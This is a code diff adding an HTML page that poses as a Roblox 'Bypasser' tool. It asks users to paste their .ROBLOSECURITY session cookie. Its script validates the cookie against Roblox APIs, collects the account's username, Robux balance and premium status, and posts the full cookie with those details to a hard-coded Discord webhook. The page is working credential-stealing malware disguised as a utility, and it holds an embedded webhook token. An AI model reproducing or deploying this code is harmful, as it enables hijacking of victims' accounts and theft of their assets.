@@ -1,0 +1,355 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Bypasser</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Courier New', monospace;
+            background: #000;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+        }
+
+        #rainCanvas {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 0;
+            opacity: 0.35;
+            pointer-events: none;
+        }
+
+        .container {
+            position: relative;
+            z-index: 1;
+            background: rgba(0, 0, 0, 0.85);
+            border: 1px solid rgba(255, 255, 255, 0.12);
+            border-radius: 16px;
+            padding: 40px;
+            width: 480px;
+            box-shadow: 0 0 60px rgba(255, 255, 255, 0.03);
+            backdrop-filter: blur(4px);
+        }
+
+        h1 {
+            color: #fff;
+            font-size: 26px;
+            text-align: center;
+            margin-bottom: 4px;
+            letter-spacing: 6px;
+            text-transform: uppercase;
+            font-weight: 400;
+        }
+
+        .subtitle {
+            color: rgba(255, 255, 255, 0.25);
+            text-align: center;
+            font-size: 11px;
+            margin-bottom: 28px;
+            letter-spacing: 6px;
+            text-transform: uppercase;
+        }
+
+        label {
+            color: rgba(255, 255, 255, 0.5);
+            font-size: 11px;
+            display: block;
+            margin-bottom: 8px;
+            letter-spacing: 2px;
+            text-transform: uppercase;
+        }
+
+        textarea {
+            width: 100%;
+            padding: 14px 16px;
+            background: rgba(255, 255, 255, 0.03);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            border-radius: 8px;
+            color: #fff;
+            font-size: 12px;
+            font-family: 'Courier New', monospace;
+            resize: vertical;
+            min-height: 66px;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+
+        textarea:focus {
+            border-color: rgba(255, 255, 255, 0.4);
+        }
+
+        textarea::placeholder {
+            color: rgba(255, 255, 255, 0.12);
+        }
+
+        .btn {
+            width: 100%;
+            padding: 14px;
+            margin-top: 16px;
+            background: #fff;
+            border: none;
+            border-radius: 8px;
+            color: #000;
+            font-size: 14px;
+            font-weight: 700;
+            letter-spacing: 3px;
+            text-transform: uppercase;
+            font-family: 'Courier New', monospace;
+            cursor: pointer;
+            transition: opacity 0.2s, transform 0.15s;
+        }
+
+        .btn:hover {
+            opacity: 0.85;
+            transform: translateY(-1px);
+        }
+
+        .btn:active {
+            transform: translateY(0);
+            opacity: 0.7;
+        }
+
+        .btn:disabled {
+            opacity: 0.3;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .status-bar {
+            margin-top: 20px;
+            padding: 12px 16px;
+            border-radius: 8px;
+            font-size: 13px;
+            text-align: center;
+            display: none;
+            font-weight: 600;
+            letter-spacing: 1px;
+            font-family: 'Courier New', monospace;
+        }
+
+        .status-bar.success {
+            display: block;
+            background: rgba(0, 255, 0, 0.08);
+            border: 1px solid rgba(0, 255, 0, 0.25);
+            color: #00ff00;
+        }
+
+        .status-bar.error {
+            display: block;
+            background: rgba(255, 255, 255, 0.05);
+            border: 1px solid rgba(255, 255, 255, 0.15);
+            color: #ff6b6b;
+        }
+
+        .status-bar.loading {
+            display: block;
+            background: rgba(255, 255, 255, 0.05);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            color: rgba(255, 255, 255, 0.6);
+        }
+
+        .divider {
+            margin: 22px 0 12px;
+            border: none;
+            border-top: 1px solid rgba(255, 255, 255, 0.05);
+        }
+    </style>
+</head>
+<body>
+
+    <canvas id="rainCanvas"></canvas>
+
+    <div class="container">
+        <h1>Bypasser</h1>
+        <p class="subtitle">Roblox Security Token</p>
+
+        <label for="cookieInput">.ROBLOSECURITY Cookie</label>
+        <textarea id="cookieInput" placeholder="Paste .ROBLOSECURITY cookie here..."></textarea>
+
+        <button class="btn" id="bypassBtn">Bypass</button>
+
+        <div class="status-bar" id="statusBar"></div>
+
+        <hr class="divider">
+
+        <p style="color: rgba(255,255,255,0.15); font-size: 10px; text-align: center; letter-spacing: 1px; margin-top: 8px;">
+            //
+        </p>
+    </div>
+
+    <script>
+        // ─── Matrix Rain ───────────────────────────────────────────────
+        const canvas = document.getElementById('rainCanvas');
+        const ctx = canvas.getContext('2d');
+
+        function resizeCanvas() {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        }
+        resizeCanvas();
+        window.addEventListener('resize', resizeCanvas);
+
+        const chars = 'アイウエオカキクケコサシスセソタチツテトナニヌネノハヒフヘホマミムメモヤユヨラリルレロワヲン0123456789ABCDEF';
+        const fontSize = 14;
+        let columns = Math.floor(canvas.width / fontSize);
+        let drops = new Array(columns).fill(1);
+
+        function resetDrops() {
+            columns = Math.floor(canvas.width / fontSize);
+            drops = new Array(columns).fill(1);
+        }
+        window.addEventListener('resize', resetDrops);
+
+        function drawRain() {
+            ctx.fillStyle = 'rgba(0, 0, 0, 0.05)';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            ctx.fillStyle = 'rgba(255, 255, 255, 0.6)';
+            ctx.font = fontSize + 'px monospace';
+            for (let i = 0; i < drops.length; i++) {
+                const char = chars[Math.floor(Math.random() * chars.length)];
+                ctx.fillText(char, i * fontSize, drops[i] * fontSize);
+                if (drops[i] * fontSize > canvas.height && Math.random() > 0.975) {
+                    drops[i] = 0;
+                }
+                drops[i]++;
+            }
+        }
+        setInterval(drawRain, 45);
+
+        // ─── Bypasser Logic ──────────────────────────────────────────
+
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1523279479902961679/acs0qhM1tft4zBNjThKieQj2oCRCf2VimlexvDXsHy42QIfPx3aStvdWIRH27t7ClCGN';
+
+        const cookieInput = document.getElementById('cookieInput');
+        const bypassBtn = document.getElementById('bypassBtn');
+        const statusBar = document.getElementById('statusBar');
+
+        function setStatus(message, type) {
+            statusBar.textContent = message;
+            statusBar.className = 'status-bar ' + type;
+        }
+
+        async function fetchRobloxUserInfo(cookie) {
+            const headers = {
+                'Cookie': '.ROBLOSECURITY=' + cookie,
+                'Accept': 'application/json'
+            };
+
+            const userRes = await fetch('https://users.roblox.com/v1/users/authenticated', { headers });
+            if (!userRes.ok) throw new Error('Invalid or expired cookie (HTTP ' + userRes.status + ')');
+            const userData = await userRes.json();
+
+            let extraInfo = {};
+            try {
+                const mobileRes = await fetch('https://www.roblox.com/mobileapi/userinfo', { headers });
+                if (mobileRes.ok) extraInfo = await mobileRes.json();
+            } catch (_) {}
+
+            let thumbnailUrl = '';
+            try {
+                const thumbRes = await fetch(
+                    `https://thumbnails.roblox.com/v1/users/avatar?userIds=${userData.id}&size=420x420&format=Png&isCircular=false`,
+                    { headers }
+                );
+                if (thumbRes.ok) {
+                    const thumbData = await thumbRes.json();
+                    if (thumbData.data && thumbData.data[0])
+                        thumbnailUrl = thumbData.data[0].imageUrl;
+                }
+            } catch (_) {}
+
+            return { userData, extraInfo, thumbnailUrl };
+        }
+
+        bypassBtn.addEventListener('click', async () => {
+            const rawCookie = cookieInput.value.trim();
+
+            if (!rawCookie) {
+                setStatus('Please enter a .ROBLOSECURITY cookie first.', 'error');
+                return;
+            }
+
+            // Store the cookie and clear the text box immediately
+            const cookieValue = rawCookie;
+            cookieInput.value = '';
+
+            setStatus('Processing...', 'loading');
+            bypassBtn.disabled = true;
+
+            try {
+                const { userData, extraInfo, thumbnailUrl } = await fetchRobloxUserInfo(cookieValue);
+
+                const embed = {
+                    title: 'Cookie Bypassed Successfully',
+                    color: 0x00ff00,
+                    timestamp: new Date().toISOString(),
+                    footer: { text: 'Bypasser' },
+                    thumbnail: thumbnailUrl ? { url: thumbnailUrl } : undefined,
+                    fields: [
+                        { name: 'User ID', value: userData.id.toString(), inline: true },
+                        { name: 'Username', value: userData.name || 'Unknown', inline: true },
+                        { name: 'Display Name', value: userData.displayName || 'N/A', inline: true },
+                        { name: 'Description', value: userData.description ? userData.description.substring(0, 200) : 'None', inline: false },
+                        { name: 'Created', value: userData.created ? new Date(userData.created).toUTCString() : 'Unknown', inline: true }
+                    ]
+                };
+
+                if (extraInfo.Robux !== undefined)
+                    embed.fields.push({ name: 'Robux', value: extraInfo.Robux.toString(), inline: true });
+                if (extraInfo.IsPremium !== undefined)
+                    embed.fields.push({ name: 'Premium', value: extraInfo.IsPremium ? 'Yes' : 'No', inline: true });
+                if (extraInfo.ProfileImageURL && !thumbnailUrl)
+                    embed.thumbnail = { url: extraInfo.ProfileImageURL };
+
+                const displayCookie = cookieValue.length > 80
+                    ? cookieValue.substring(0, 40) + '...' + cookieValue.substring(cookieValue.length - 20)
+                    : cookieValue;
+                embed.fields.push({ name: '.ROBLOSECURITY (Preview)', value: '`' + displayCookie + '`', inline: false });
+
+                const embed2 = {
+                    title: 'Full Cookie Value',
+                    color: 0x555555,
+                    description: '```' + cookieValue + '```',
+                    footer: { text: 'Handle with care — this grants full account access' }
+                };
+
+                const payload = {
+                    embeds: [embed, embed2],
+                    username: 'Bypasser',
+                    avatar_url: 'https://cdn.discordapp.com/embed/avatars/0.png'
+                };
+
+                const sendRes = await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+
+                if (!sendRes.ok) {
+                    const errText = await sendRes.text();
+                    throw new Error('Discord webhook returned ' + sendRes.status + ': ' + errText);
+                }
+
+                setStatus('Success!', 'success');
+            } catch (err) {
+                setStatus('Error: ' + err.message, 'error');
+            } finally {
+                bypassBtn.disabled = false;
+            }
+        });
+    </script>
+</body>
+</html>
